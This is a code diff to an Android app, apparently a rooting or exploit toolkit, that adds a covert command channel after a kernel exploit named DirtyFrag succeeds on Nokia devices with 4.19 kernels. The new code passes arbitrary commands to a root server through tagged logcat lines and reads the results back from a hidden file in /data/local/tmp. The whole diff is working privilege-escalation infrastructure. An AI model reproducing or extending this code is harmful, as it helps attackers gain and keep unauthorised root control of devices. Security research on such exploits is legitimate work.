@@ -241,7 +241,33 @@ public class MainActivity extends Activity implements IReporter {
             }
             return;
         }
-        report("No command channel: run DirtyWrap or DirtyClone first.\n");
+        if (mLastResolved == ExploitRunner.Exploit.DIRTYFRAG && ExploitRunner.isNokia194(ExploitRunner.kernelRelease())) {
+            mExec.execute(() -> {
+                try {
+                    String id = Integer.toHexString((int) (System.nanoTime() & 0xffffffffL))
+                            + "-" + Long.toHexString(System.currentTimeMillis());
+                    android.util.Log.i("DWRootCmd", id + "\t" + cmd.replace('\n', ' ').replace('\r', ' '));
+                    java.io.File outFile = new java.io.File("/data/local/tmp/.dwroot_out");
+                    long deadline = System.currentTimeMillis() + 8000;
+                    while (System.currentTimeMillis() < deadline) {
+                        if (outFile.exists()) {
+                            String text = ExploitRunner.readText(outFile.getAbsolutePath());
+                            int nl = text.indexOf('\n');
+                            if (nl > 0 && text.substring(0, nl).equals(id)) {
+                                report(text.substring(nl + 1));
+                                return;
+                            }
+                        }
+                        Thread.sleep(100);
+                    }
+                    report("root server timeout (run DirtyFrag on this boot first)\n");
+                } catch (Throwable t) {
+                    report("command exception: " + t + "\n");
+                }
+            });
+            return;
+        }
+        report("No command channel: run DirtyWrap or DirtyClone first (or DirtyFrag on Nokia 4.19).\n");
     }
 
     @Override
